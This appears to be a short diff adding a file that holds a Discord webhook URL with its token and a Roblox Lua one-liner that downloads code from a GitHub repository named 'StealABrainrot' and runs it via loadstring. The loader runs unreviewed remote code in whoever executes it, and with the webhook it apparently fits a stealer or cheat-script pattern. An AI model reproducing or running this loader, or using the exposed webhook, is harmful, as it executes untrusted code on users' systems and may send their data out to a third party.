@@ -1,0 +1,3 @@
+https://discordapp.com/api/webhooks/1429445334509027449/lMP8ugEDOLoRkxSefHrvvz47kPTLR4nspIVHppQfjQZ0UjVCHr0XNO0_glN1AuBMmync
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Color-techno/StealABrainrot/refs/heads/main/Spawner"))()
